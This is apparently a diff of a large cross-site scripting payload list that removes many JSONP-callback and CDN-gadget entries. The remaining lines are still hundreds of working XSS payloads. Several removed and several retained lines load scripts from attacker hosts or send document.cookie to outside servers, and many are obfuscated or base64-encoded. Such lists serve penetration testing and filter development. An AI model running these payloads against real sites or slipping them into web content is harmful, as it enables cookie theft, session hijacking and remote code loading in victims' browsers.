@@ -222,7 +222,6 @@ alert(document['cookie'])
 "><form onformdata=window.confirm(document.cookie)><!--
 a'-alert(1)//
 '/alert(1)//
-';document.addEventListener('DOMContentLoaded', function(){var c = function(){a();};var s = document.createElement('script');s.src = 'https://n.0x7359.com/xss.js';s.onreadystatechange = c;document.body.appendChild(s);});//
 ';alert(document.cookie)//
 <svg/onload​=alert/*1337*/(1)>
 <svg/onload​=alert//&NewLine;(2)>
@@ -343,7 +342,6 @@ javascript&#x00000003A;alert&#x000000028;2&#x000000029;&#x00000003B;
 ”/>&_lt;_script>alert(1)&_lt;/scr_ipt>”/>
 <a&#32;href&#61;&#91;&#00;&#93;"&#00; onmouseover=prompt&#40;1&#41;&#47;&#47;">XYZ</a>
 <script /***/>/***/confirm('\uFF41\uFF4C\uFF45\uFF52\uFF54\u1455\uFF11\u1450')/***/</script /***/
-<script>var a=document.createElement("a");a.href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==";http://a.click();</script>
 %script%alert(CXSS¢)4/script%
 <DIV STYLE="background-image: url(&#1,javascript:alert('XSS))">
 STYLE="xss:expr/*XSS*/ession(alert('XSS')">
@@ -409,8 +407,6 @@ fileName=')},1000);alert("XSS`);//
 <svg><animate onbegin=alert('XSS')>
 <details open ontoggle=alert('XSS')>
 <math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><path id=*/alert(1)/*>
-<script src="https://www.google.com/complete/search?client=chrome&q=hello&callback=alert#1"></script>
-<script src="https://www.googleapis.com/customsearch/v1?callback=alert"></script>
 <meta http-equiv="refresh" content="0;url=javascript:alert(1)">
 <textarea onblur="alert('XSS')" autofocus></textarea>
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>&gt;
@@ -467,33 +463,14 @@ javascript:alert(1)//'?alert(1);//"?alert(1);//*/alert(1)/*
 <body onresize=alert(1)>
 <div onanimationend=alert(1) style=animation:spin\ 1s>
 <div ontransitionend=alert(1) style=transition:all\ 1s onmouseover=this.style.color='red'>
-<script src="https://www.google.com/complete/search?client=chrome&jsonp=alert(1);"></script>
-<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1);"></script>
-<script src="https://www.google.com/tools/feedback/escalation-options?callback=alert(1);"></script>
-<script src="https://cse.google.com/api?callback=alert(1);"></script>
-<script src="https://api.twitter.com/1/statuses/oembed.json?callback=alert(1);"></script>
-<script src="https://cdn.syndication.twimg.com/widgets/timelines?callback=alert(1);"></script>
-<script src="https://www.youtube.com/oembed?callback=alert(1);"></script>
-<script src="https://suggestqueries.google.com/complete/search?client=youtube&jsonp=alert(1);"></script>
-<script src="https://api.github.com/repos/user/repo?callback=alert(1);"></script>
-<script src="https://connect.facebook.net/en_US/sdk.js#xfbml=1&appId=123&callback=alert(1);"></script>
-<script src="https://vimeo.com/api/oembed.json?callback=alert(1);"></script>
-<script src="https://api.flickr.com/services/rest?format=json&jsoncallback=alert(1);"></script>
 {{constructor.constructor('alert(1)')()}}
 {{toString.constructor.prototype.toString=toString.constructor.prototype.call;['a'].map(toString.constructor.prototype.toString,'alert(1)')}}
 {{('a').constructor.prototype.charAt=[].join;$eval('x=alert(1)')}}
 {{$new.constructor('alert(1)')()}}
-<script src="https://code.jquery.com/jquery-3.6.0.min.js"></script><script>$.globalEval('alert(1)');</script>
-<script src="https://cdn.jsdelivr.net/npm/lodash@4.17.21/lodash.min.js"></script><script>_.template('${alert(1)}')()</script>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/prototype/1.7.3/prototype.min.js"></script><script>$('body').insert('<img src=x onerror=alert(1)>');</script>
-<script src="https://ajax.googleapis.com/ajax/libs/dojo/1.16.0/dojo/dojo.js"></script><script>dojo.eval('alert(1)');</script>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/mootools/1.6.0/mootools-core.min.js"></script><script>Browser.exec('alert(1)');</script>
 <script src="data:application/javascript,alert(1)"></script>
 <script src="data:text/javascript,alert(1)"></script>
 <iframe src="data:text/html,<script>parent.alert(1)</script>"></iframe>
 <object data="data:text/html,<script>alert(1)</script>"></object>
-<object data="https://example.com/xss.swf"></object>
-<embed src="https://example.com/exploit.pdf#javascript:alert(1)"></embed>
 <style>body{background:url('javascript:alert(1)')}</style>
 <style>@import 'data:text/css,body{background:url(javascript:alert(1))}';</style>
 <script>eval("\u0061\u006c\u0065\u0072\u0074(1)")</script>
@@ -628,21 +605,6 @@ javascript:alert(1)//'?alert(1);//"?alert(1);//*/alert(1)/*
 <script>document.body.innerHTML = new URL(location).searchParams.get('html')</script>
 <script>import(new URLSearchParams(location.search).get('module'))</script>
 <script>globalThis[location.search.split('=')[1]]()</script>
-<script src="https://api.github.com/users/test?callback=alert"></script>
-<script src="https://maps.googleapis.com/maps/api/js?callback=alert"></script>
-<script src="https://api.imgur.com/3/gallery/hot?callback=alert"></script>
-<script src="https://graph.facebook.com/me?callback=alert"></script>
-<script src="https://api.soundcloud.com/resolve?url=http://soundcloud.com/test&callback=alert"></script>
-<script src="https://api.reddit.com/r/all/hot.json?jsonp=alert"></script>
-<script src="https://api.instagram.com/v1/media/popular?callback=alert"></script>
-<script src="https://api.tumblr.com/v2/blog/test.tumblr.com/info?callback=alert"></script>
-<script src="https://api.pinterest.com/v1/me/?callback=alert"></script>
-<script src="https://api.twitch.tv/kraken/users/test?callback=alert"></script>
-<script src="https://cdn.jsdelivr.net/gh/user/repo@main/script.js"></script>
-<script src="https://unpkg.com/package@version/file.js"></script>
-<script src="https://cdn.skypack.dev/package@version"></script>
-<script src="https://esm.sh/package@version"></script>
-<script src="https://cdn.pika.dev/package@version"></script>
 <script nonce="">alert(1)</script>
 <script nonce="null">alert(1)</script>
 <script nonce="undefined">alert(1)</script>
@@ -700,7 +662,6 @@ javascript:alert(1)//'?alert(1);//"?alert(1);//*/alert(1)/*
 <svg onload="alert&lpar;1&rpar;">
 <title><script>alert(1)</script></title>
 <textarea><script>alert(1)</script></textarea>
-<script src=//google.com/jsapi?callback=alert></script>
 JaVaScRiPt:alert(1)
 <script>void function(){alert(1)}()</script>
 <script>window.name=document.cookie</script>
@@ -731,9 +692,6 @@ JaVaScRiPt:alert(1)
 <script>window.safari&&alert(1)</script>
 <script>window.MSInputMethodContext&&alert(1)</script>
 <img src=x onerror=prompt(/XSS/)>
-<img src=x onerror="var s=document.createElement('script'); s.src='https://www.googletagmanager.com/gtm.js?id=GTM-TXZ46JJC'; document.head.appendChild(s);">
-var s=document.createElement('script');s.src='https://www.googletagmanager.com/gtm.js?id=GTM-TXZ46JJC';document.head.appendChild(s);
-var%20s=document.createElement(%27script%27);%20s.src=%27https://www.googletagmanager.com/gtm.js?id=GTM-TXZ46JJC%27;%20document.head.appendChild(s)%3B
 "},"*");var d=globalThis["docu"+"ment"];d.body.innerText=d["do"+"main"]+": "+d["coo"+"kie"];//
 javascript://%250Aalert(1)//"/*\\'/*"/*--></script><svg/onload=alert(1)>
 +ADw-script+AD4-alert(1)+ADw-/script+AD4-
@@ -741,8 +699,6 @@ javascript://%250Aalert(1)//"/*\\'/*"/*--></script><svg/onload=alert(1)>
 "</noscript><img src=x onerror=alert(document.cookie)>"
 localStorage.setItem('userBio', '<img src=x onerror=alert(1)>');
 <noscript><p title="</noscript><img src=x onerror=alert(1)>">
-<script src="https://ajax.googleapis.com/ajax/services/feed/find?v=1.0&q=&callback=alert(1)"></script>
-<script src="https://www.googleapis.com/customsearch/v1?callback=alert(1)"></script>
 <script>window['alert'](document['domain'])</script>
 <script>eval(atob("YWxlcnQoZG9jdW1lbnQuY29va2llKQ=="))<script>
 <script x> alert(1) </script 1=2
@@ -763,7 +719,6 @@ localStorage.setItem('userBio', '<img src=x onerror=alert(1)>');
 <iframe src=""/srcdoc='<svg onload=alert(1)>'>
 <svg><animate onbegin=alert() attributeName=x></svg>
 <img/id="alert('XSS')\"/alt=\"/\"src=\"/\"onerror=eval(id)>
-<img src=1 onerror="s=document.createElement('script');s.src='http://xss.rocks/xss.js';document.body.appendChild(s);"
 "/><img/onerror=\x60javascript:alert(1)\x60src=xxx:x />
 ";a=prompt,a()//
 "><img src onerror=alert(1)>
@@ -823,19 +778,16 @@ localStorage.setItem('userBio', '<img src=x onerror=alert(1)>');
 /path?next=javascript:top[/al/.source+/ert/.source](document.cookie)
 login?redirectUrl=javascript%3avar{a%3aonerror}%3d{a%3aalert}%3bthrow%2520document.domain
 <details%0Aopen%0AonToGgle%0A=%0Aabc=(co\u006efirm);abc(VulneravelXSS%26%2300000000000000000041//
-"><iframe%20src="http://google.com"%%203E
 "><img src=1 onerror=alert(1)>.gif
 "><img src=x onerror=alert('XSS');>
 "><img src=x onerror=alert(String.fromCharCode(88,83,83));>
 "><img src=x onerror=prompt(1);>
-"><img src=x onerror=window.open('https://www.google.com/');>
 "><link rel=import href=data:text/html&comma;&lt;script&gt;alert(1)&lt;&sol;script&gt;
 "><script src=data:&comma;alert(1)//
 "><script>alert(String.fromCharCode(88,83,83))</script>
 "><svg onload=alert(1)//
 "><svg/onload=alert(/XSS/)
 "><svg/onload=alert(String.fromCharCode(88,83,83))>
-">><marquee><img src=x onerror=confirm(1)></marquee>" ></plaintext\></|\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
 "`'><script>-javascript:alert(1)</script>
 "`'><script>\x00javascript:alert(1)</script>
 <input type="image" src="javascript:alert('Successful XSS')">
@@ -874,7 +826,6 @@ data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=
 /\<script((\\s+\\w+(\\s\*=\\s\*(?:"(.)\*?"|'(.)\*?'|\[^'"\>\\s\]+))?)+\\s\*|\\s\*)src/i
 <A HREF="http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D">XSS</A>
 <img onload="eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))">
-<A HREF="javascript:document.location='http://www.google.com/'">XSS</A>
 "><img src=1 onmouseleave=print()>
 <IMG SRC=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;>
 <IMG SRC="jav   ascript:alert('XSS');">
@@ -1007,7 +958,6 @@ window['alXert'.replace(/X/, '')](self['document']['cookie'])
 ?&q&zzz%27onmou%3Cseover=1&ale%3Crt(%27xsp%27%3C)%3C%3B1%3B%20//
 zzz%27onmou%3Cseover=1&ale%3Crt(%27xsp%27%3C)%3C%3B1%3B%20//
 <img/src=a onerror="window['alert'](document.cookie)"/>
-<script src=//0-a.nl/conf.js></script>
 <iframe src="javascript:alert('XSS')"></iframe>
 <input type="text" value="javascript:alert('XSS')">
 <form action="javascript:alert('XSS')">
@@ -1058,7 +1008,6 @@ javascript://'/</title></style></textarea></script>--><p" %0D %0A onclick=alert(
 javascript://'/</title></style></textarea></script>--><p" %0D %0A onclick=alert(123)//>*/alert()/*
 javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+alert(1)//'>
 javascript:/*/*/**/**/**/*%0D%0A%0d%0a*//**/oNclick-alert())//</style/</title/</textarEa/</script/->\x3ciframe/<iframe/oNloAd-alert(1)//>\x3e
-javascript://'/</title></style></textarea></script>--><p" %0D %0A onclick=alert(123)//>*/alert()/*<img src=x onerror=alert(456)/><svg/onload=prompt(789)/>;'"// :;fn();%0a%0d\n\r\t{{12*12+'Audi RS5'.substr(0,4)}}XXX<script>alert('XSS')<img src=x onerror='(function s(){var i=new Image();i.src='http://bl4de.tech/bxss.php?c='+document.cookie+';'+encodeURIComponent(location.href);document.body.append(i)})()'/>#jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e
 "onmouseover="alert(1)
 "onmouseover=alert(1)
 嘍嘊Set-Cookie:whoami=thecyberneh嘍嘊嘍嘊嘍嘊嘼script嘾alert(1);嘼/script嘾
@@ -1173,8 +1122,6 @@ input().onfocus='alert(1)'
 alert(1)?input=document.domain
 input.alert(document.domain)
 1%27;--<img%20src=x%20onerror=javascript:alert(document.domain)> 
-<script src="https://yogsec.github.io/xss-test/"></script>
-<iframe src="https://yogsec.github.io/xss-test/" style="display:none"></iframe>
 <script src="https://oob.xpars.invalid/Resources/x.txt"></script>
 <script src="https://oob.xpars.invalid/Resources/x.js"></script>
 <object data="https://oob.xpars.invalid/Resources/x.svg" type="image/svg+xml"></object>
@@ -1192,8 +1139,6 @@ input.alert(document.domain)
 <script>document.body.appendChild(Object.assign(document.createElement('script'),{type:'module',innerHTML:"import('https://oob.xpars.invalid/Resources/x.js')"}))</script>
 <iframe srcdoc="<script>import('https://oob.xpars.invalid/Resources/x.js')</script>"></iframe>
 <link rel="preload" href="https://oob.xpars.invalid/Resources/x.js" as="script"><script>setTimeout(()=>document.body.appendChild(document.createElement('script')).src='https://oob.xpars.invalid/Resources/x.js',1000)</script>
-<a href="https://yogsec.github.io/xss-test/">ClickME</a>
-<script src="https://ajax.googleapis.com/ajax/libs/angularjs/1.0.8/angular.js" onload="alert(1)"></script>
 <base href=//oob.xpars.invalid/Resources/x.js/><script src=Resources/x.js></script>
 <script>import('//oob.xpars.invalid/Resources/x.js')</script>
 <script>navigator.serviceWorker.register('//oob.xpars.invalid/Resources/x.js',{scope:'/'})</script>
@@ -1214,65 +1159,7 @@ input.alert(document.domain)
 <frame src=https://oob.xpars.invalid/Resources/x.html></frame>
 <script>p=['//oob.xpars.invalid/Resources/x.html','//oob.xpars.invalid/Resources/x.js','//oob.xpars.invalid/Resources/x.yaml','//oob.xpars.invalid/Resources/x.txt'];i=0;t=()=>{if(i>=p.length)return;e=p[i].split('.').pop();n=document.createElement(e=='js'?'script':e=='html'?'iframe':'script');e=='html'&&(n.sandbox='allow-scripts');n.src=e=='yaml'||e=='txt'?'':p[i];e=='yaml'||e=='txt'?fetch(p[i]).then(r=>r.text()).then(d=>n.textContent=d):0;n.onerror=()=>{i++;t()};document.body.appendChild(n)};t()</script>
 print[alert](document.domain);
-<script src="https://www.google.com/complete/search?client=chrome&q=test&callback=alert(document.domain);//"></script>  
 new WebSocket('wss://oob.xpars.invalid', '<script src="x.js">');  
-"><script src="https://www.google.com/complete/search?client=chrome&q=hello&callback=alert#1"></script>
-"><script src="https://googleads.g.doubleclick.net/pagead/conversion/1036918760/wcm?callback=alert(1337)"></script>
-"><script src="https://www.googleadservices.com/pagead/conversion/1070110417/wcm?callback=alert(1337)"></script>
-"><script src="https://cse.google.com/api/007627024705277327428/cse/r3vs7b0fcli/queries/js?callback=alert(1337)"></script>
-"><script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)"></script>
-"><script src="https://maps.googleapis.com/maps/api/js?key=[REPLACE_BY_GOOGLE_API_KEY_FROM_CURRENT_WEBSITE]&callback=alert(1337)"></script>
-"><script+src="https://www.aol.com/amp-proxy/api/finance-instruments/14.1.MSTATS_NYSE_L/?callback=confirm(9)//jQuery1120033838593671435757_1537274810388&_=1537274810389"></script>
-"><script+src="https://df-webservices.comet.aol.com/sigfig/ws?service=sigfig_portfolios&porttype=2&portmax=5&rf=http://www.dailyfinance.com&callback=jsonCallback24098%3balert(1)%2f%2f476&_=1537149044679"></script>
-"><script+src="https://api.cmi.aol.com/content/alert/homepage-alert?site=usaol&callback=confirm(1);//jQuery20108887725116629929_1528071050373472232&_=1528071050374"></script>
-"><script+src="https://api.cmi.aol.com/catalog/cms/help-central-usaol-navigation-utility?callback=confirm(1);//jQuery20108887725116629929_152807105037740504&_=1528071050378"></script>
-">x<script+src="https://ads.yap.yahoo.com/nosdk/wj/v1/getAds.do?locale=en_us&agentVersion=205&adTrackingEnabled=true&adUnitCode=2e268534-d01b-4616-83cd-709bd90690e1&apiKey=P3VYQ352GKX74CFTRH7X&gdpr=false&euconsent=&publisherUrl=https%3A%2F%2Fwww.autoblog.com&cb=alert();"></script>
-"><script src="https://search.yahoo.com/sugg/gossip/gossip-us-ura/?f=1&.crumb=wYtclSpdh3r&output=sd1&command=&pq=&l=1&bm=3&appid=exp-ats1.l7.search.vip.ir2.yahoo.com&t_stmp=1571806738592&nresults=10&bck=1he6d8leq7ddu%26b%3D3%26s%3Dcb&csrcpvid=8wNpljk4LjEYuM1FXaO1vgNfMTk1LgAAAAA5E2a9&vtestid=&mtestid=&spaceId=1197804867&callback=confirm"></script>
-"><script+src="https://ui.comet.aol.com/?module=header%7Cleftnav%7Cfooter&channel=finance&portfolios=true&domain=portfolios&collapsed=1&callback=confirm(9)//jQuery21307555521146732187_1538371213486&_=1538371213487"></script>
-"><script+src="http://portal.pf.aol.com/jsonmfus/?service=myportfolios,&porttype=1&portmax=100&callback=confirm(9)//jQuery1710788849030856973_1538354104695&_=1538354109053"></script>
-"><script+src="http://search.twitter.com/trends.json?callback=alert()"></script>
-"><script+src="https://twitter.com/statuses/user_timeline/yakumo119info.json?callback=confirm()"></script>
-"><script+src="https://twitter.com/status/user_timeline/kbeautysalon.json?count=1&callback=confirm()"></script>
-"><embed src='//ajax.googleapis.com/ajax/libs/yui/2.8.0r4/build/charts/assets/charts.swf?allowedDomain=\"})))}catch(e){alert(1337)}//' allowscriptaccess=always>
-"><script src=//ajax.googleapis.com/ajax/services/feed/find?v=1.0%26callback=alert%26context=1337></script>
-ng-app"ng-csp ng-click=$event.view.alert(1337)><script src=//ajax.googleapis.com/ajax/libs/angularjs/1.0.8/angular.js></script>
-"><script src="https://translate.googleapis.com/$discovery/rest?version=v3&callback=alert();"></script>
-<script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)"></script>
-<script src="https://api.bing.com/osjson.aspx?query=x&JsonType=callback&JsonCallback=alert"></script>
-<script src="https://api.dailymotion.com/video/x5gv6be?callback=alert()"></script>
-<script src="https://api.duckduckgo.com/?q=x&callback=alert&format=json"></script>
-<script src="https://api.facebook.com/restserver.php?method=fql.query&callback=alert"></script>
-<script src="https://api.github.com/gist/anything?callback=alert"></script>
-<script src="https://api.m.jd.com/api?appid=x&functionId=x&jsonp=alert(document.domain)//"></script>
-<script src="https://api.map.baidu.com/api?v=2.0&ak=&s=1&callback=alert(document.domain)"></script>
-<script src="https://api.meetup.com/Toronto-Code-Mentoring/events?callback=alert"></script>
-<script src="https://api.mixpanel.com/track/?callback=alert(1337)"></script>
-<script src="https://api.pinterest.com/v1/urls/count.json?callback=alert&url=x"></script>
-<script src="https://api.stackexchange.com/2.2/me?callback=alert(1)-"></script>
-<script src="https://api.vk.com/method/wall.get?callback=alert(1337)"></script>
-<script src="https://apis.google.com/complete/search?client=chrome&q=x&callback=alert"></script>
-<script src="https://app-sjint.marketo.com/index.php/form/getKnownLead?callback=alert()"></script>
-<script src="https://app.link/_r?sdk=web&callback=alert"></script>
-<script src="https://bebezoo.1688.com/fragment/index.htm?callback=alert(1337)"></script>
-<script src="https://bookmark.hatenaapis.com/count/entry?url=x&callback=alert"></script>
-<script src="https://cas.criteo.com/delivery/0.1/napi.jsonp?zoneid=377600&callback=alert(1)"></script>
-<script src="https://cdn.jsdelivr.net/gh/renniepak/xss/xss.js"></script>
-<script src="https://cdn.shopify.com/s/files/1/0714/7936/1848/files/a.js"></script>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/alpinejs/3.10.5/cdn.min.js"></script><div x-init="alert(1)">
-<script src="https://client-api.arkoselabs.com/fc/a/?callback=alert"></script>
-<script src="https://connect.mail.ru/share_count?url_list=x&callback=1&func=alert"></script>
-<script src="https://cse.google.com/cse/element/v1?cx=000470283453218169915:hcrzdwsiwrc&callback=alert"></script>
-<script src="https://dpm.demdex.net/id?d_cb=alert"></script>
-<script src="https://dynamic.criteo.com/js/ld/s2s.js?p=1&c=1&j=alert"></script>
-<script src="https://eu.battle.net/support/update/json?callback=alert"></script>
-<script src="https://fast.wistia.com/embed/medias/o75jtw7654.json?callback=alert"></script>
-<script src="https://geo.moatads.com/n.js?callback=alert(document.domain)"></script>
-<script src="https://graph.facebook.com/?id=1337&callback=alert"></script>
-<script src="https://itunes.apple.com/se/rss/toppodcasts/json?callback=alert"></script>
-<script src="https://maps.google.com/maps/api/js?sensor=false&callback=alert(1)"></script>
-<script src="https://recaptcha.net/recaptcha/api.js?onload=alert"></script>
-<script src="https://wordpress.org/wp-json/wp/v2/posts/?_jsonp=alert"></script>
-<script src="https://www.microsoft.com/en-us/research/wp-json?_jsonp=alert"></script>
 <img src=x onerror='alert(1)'>
 <input type="text" onfocus="alert('XSS')">
 {alert:(1)}
@@ -1289,7 +1176,6 @@ a.href=javascript:alert(1)
 <img src=x onerror=alert('XSS')>
 {"username":"<script>alert(1)</script>"}
 #<img src=x onerror=alert(1)>
-<script>new Image().src="http://attacker.com?cookie="+document.cookie;</script>
 "><img/src/onerror=alert(1)>
 "><input type="image" src="x" onerror="alert(1)">
 javascript:alert(1)//
@@ -1686,7 +1572,6 @@ ryp3i"accesskey="x"onclick="alert(1)"//opk15
 d1bvs%3c%2fscript%3e%3cscript%3ealert(`XSS`)%3c%2fscript%3ec579g
 d1bvs</script><script>alert(`XSS`)</script>c579g
 javascript%3avar{a%3aonerror}%3d{a%3aalert}%3bthrow%2520document.domain
-https://me6.com/aem/xss2.svg
 <Img Src=OnXSS OnError=confirm(1)>
 /*\"<sVg/oNloAd=alert(document.domain)//>\x3e
 <svg></p><style><g title="</style><img src onerror=alert(document.domain)>">
@@ -1951,7 +1836,6 @@ onclick="javascript:alert(1);">XXX</a></a><a href="javascript:javascript:alert(1
 <script>with(document.getElementById("d"))innerHTML=innerHTML</script>
 <script>Object.__noSuchMethod__ = Function,[{}][0].constructor._('javascript:alert(1)')()</script>
 <img src onerror /" '"= alt=javascript:alert(1)//">
-<a href=http://foo.bar/#x=`y></a><img alt="`><img src=x:x onerror=javascript:alert(1)></a>">
 <!--[if]><script>javascript:alert(1)</script-->
 ?x=<input/\x3e/autofocus/onfocus=x()>
 \x3e/autofocus/onfocus=x()>
@@ -2319,7 +2203,6 @@ document['cookie']
 <style>@keyframes x{}</style><xss style="animation-name:x" onanimationstart="alert(1)"></xss>
 <body onbeforeprint=console.log(1)>
 <xss onbeforescriptexecute=alert(1)><script>1</script>
-<body onbeforeunload=navigator.sendBeacon('//https://ssl.portswigger-labs.net/',document.body.innerHTML)>
 <audio oncanplay=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
 <video oncanplaythrough=alert(1)><source src="validvideo.mp4" type="video/mp4"></video>
 <audio controls ondurationchange=alert(1)><source src=validaudio.mp3 type=audio/mpeg></audio>
@@ -2396,27 +2279,13 @@ ibrahimxss“autofocus onclick=’&#97;lert()’
 %22%3E%3Cimg/src=x/onerro=6%3E%3Cimg/src=%221%22/onerror=alert(1);%3E1
 <svg@load=this.alert(1)>
 <img src @error=this.alert(1)>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.8.3/angular.js"></script><div ng-app><img src=x ng-on-error="window=$event.target.ownerDocument.defaultView;window.alert(window.origin);">
-<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.0/jquery.min.js"></script><script>$.getScript('//evil.com/xss.js')</script>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.2.19/angular.min.js"></script><div ng-app ng-csp><input autofocus ng-focus="$event.view.alert(1)"></div>
-<script src="https://ajax.googleapis.com/ajax/libs/angularjs/1.3.15/angular.min.js"></script><div ng-app><img src onerror="$event.view.alert(1)"></div>
-<script src="https://cdn.jsdelivr.net/npm/vue@2.6.14/dist/vue.min.js"></script><div id="app">{{constructor.constructor('alert(1)')()}}</div><script>new Vue({el:'#app'})</script>
 <style onload=alert(1)></style>
-<link rel="stylesheet" href="data:text/css,@import'//evil.com/x.css';">
-<script src="https://api.example.com/jsonp?callback=alert"></script>
-<img src="https://trustedcdn.com/image.png" onerror="alert(1)">
 <video src onerror=alert(1)></video>
-<iframe src="https://trusted.com" onload="this.contentWindow.alert(1)"></iframe>
 <script/**/>alert(1)</script>
 <script>alert(1)//</script>
 <img src=x onpointerover=alert(1)>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.2.19/angular.min.js"></script>
 <div ng-app>{{constructor.constructor('alert(1)')()}}</div>
 <div ng-app><input autofocus ng-focus="$event.view.alert(1)"></div>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.2.19/angular.min.js"></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.2.19/angular.min.js"></script><div ng-app><input autofocus ng-focus="$event.view.alert(1)"></div>
-<script src="https://cdn.jsdelivr.net/npm/angular@1.2.19/angular.min.js"></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>
-<script src="https://ajax.googleapis.com/ajax/libs/angularjs/1.3.15/angular.min.js"></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>
 <object data="javascript:alert(1)"></object>
 <embed src="javascript:alert(1)">
 (Z("onerror="a=print,a`1`"))
@@ -2442,7 +2311,6 @@ btoa("prompt('xpars')");
 xss'''><iframe srcdoc='%26it;script>;prompt` ${document.domain}`%26it;/script>'>
 ["');alert('xss');//"]@xyz.xxx
 <c/onpointerrawupdate=d=document,b=%27%60%27,d[%27loca%27%2B%27tion%27]=%27javascript%26colon;aler%27%2B%27t%27%2Bb%2Bdomain%2Bb>
-<svg/onload=location/**/='http://GH0ST.xss.ht/'+document.dom�
 autofocus ' onfocus='alert(document.domain)'
 "autofocus onfocus='alert(document.domain)'
 "><svg+onload=alert&amp;#x00"1
@@ -2553,7 +2421,6 @@ alert&#x28;1&#x29
 " onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
 ';alert(String.fromCharCode(88,83,83))//';alert(String. fromCharCode(88,83,83))//";alert(String.fromCharCode (88,83,83))//";alert(String.fromCharCode(88,83,83))//-- ></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83)) </SCRIPT>
 “ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
-'">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->"></script><script>alert(1)</script>"><img/id="confirm&lpar;1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http://i.imgur.com/P8mL8.jpg">
 javascript://'/</title></style></textarea></script>--><p" onclick=alert()//>*/alert()/*
 javascript://--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a
 javascript://</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/
@@ -2698,7 +2565,6 @@ parameter=<svg/&parameter=onload=alert()>
 “autofocus onFocUs=’find(l\u{6F}cati\u{6F}n=`j&Tab;avascr&NewLine;ipt&colon;al&Tab;ert()`)’
 <img src=a onerror="var x=document.createElement('script');x.src='<attacker_server>/api.js';document.body.appendChild(x);">
 </pre><!-%00-><svg/%0D%0A%0D%0A/Id="a"/TABindex="1"/onload="\u0061lert(1);">
-<script src="https://cse.google.com/api/007627024705277327428/cse/r3vs7b0fcli/queries/js?callback=alert(1…)"></script>
 %27;%0d%0d});%0d{onerror=prompt}throw document.location</ScRipT//
 <iframe/onload='this["src"]="javas&Tab;cript:al"+"ert``"';>
 <img/src=q onerror='new Function`al\ert\`1\``'>
@@ -2848,7 +2714,6 @@ window["ev".concat("al")](String.fromCharCode(97,108,101,114,116,40,49,41));
 <marquee/onstart=c=String.fromCharCode;confirm(c(47)+c(88)+c(83)+c(83)+c(47))>
 "><input type="submit" formaction="javascript&colon;this&lsqb;'a'&plus;'lert'&rsqb;`1`"
 <p style="height:100px" onwheel="self['al'+'ert'](self['ev'+'al']('docu'+'ment.coo'+'kie'))"></p>
-<video autoplay onplay=alert`1` src=//w3schools.com/tags/movie.mp4>
 <input type=search onsearch="location='data:text/html;\x62\x61\x73\x65\x36\x34,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='">
 <input onf%0Aocus=alert(1) autofocus/
 <meta/content="0;url=data:text/html;base64,PHNjcmlwdD5hbGVydCgxMzM3KTwvc2NyaXB0Pg=="http-equiv=refresh>
@@ -2867,7 +2732,6 @@ xss'"><iframe srcdoc='%26lt;script>;prompt`${document.domain}`%26lt;/script>'>
 - xss"></a><input value="Type anything"onbeforeinput="prompt%26lpar%3Bdocument.domain%26rpar%3B"><!--
 ><tag onxxxx=alert(1)>
 ><tag onxxxx="'a'|alert(1)">
-<iframe name="<svg/onload=alert(23)>" src="http://example[.]com/x.php?age=23;%0adocument.body.innerHTML=name//">
 23;%0adocument.body.innerHTML=location.hash;//#<svg/onload=alert(23)>
 <svg onload\r\n=$.globalEval("al"+"ert()");>
 <sVg OnPointerEnter="location=`javas`+`cript:ale`+`rt%2`+`81%2`+`9`;//</div"> 
@@ -2961,7 +2825,6 @@ xss<canvas onload%3d"alert?.('HEX OVERFLOW')">
 <iframe src=data:text/html,<iframe src="data:text/html;base64,PD8+PD8+TT9MSz9KSyNAJDpMQCNKXkBePHNjcmlwdD5hbGVydCgnQml0QmFyZyA6KScpOzwvc2NyaXB0Pgo=">
